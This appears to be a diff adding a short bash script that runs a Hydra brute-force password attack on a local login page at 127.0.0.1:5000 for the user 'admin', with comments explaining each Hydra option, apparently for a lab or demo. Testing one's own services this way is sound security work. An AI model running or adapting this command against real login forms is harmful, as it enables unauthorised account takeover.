@@ -1,0 +1,33 @@
+#!/bin/bash
+
+echo "============================================="
+echo "Starting Hydra Brute-Force Attack Simulation"
+echo "Target: http://127.0.0.1:5000/login"
+echo "User: admin"
+echo "Wordlist: wordlists/passwords.txt"
+echo "============================================="
+
+# Check if hydra is installed
+if ! command -v hydra &> /dev/null
+then
+    echo "Error: hydra is not installed or not in your PATH."
+    echo "Please install hydra (e.g., brew install hydra, sudo apt install hydra) and try again."
+    exit 1
+fi
+
+# Run Hydra
+# -l: Login name
+# -P: Password list
+# -s: Port
+# http-post-form: Module to use
+# "/login:username=^USER^&password=^PASS^:Invalid credentials!"
+#   1. Path
+#   2. POST data (replacing user/pass with placeholders)
+#   3. Failure string (if this string is found, the attempt failed)
+
+hydra -l admin -P wordlists/passwords.txt 127.0.0.1 -s 5000 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials!"
+
+echo "============================================="
+echo "Attack Finished."
+echo "============================================="
+
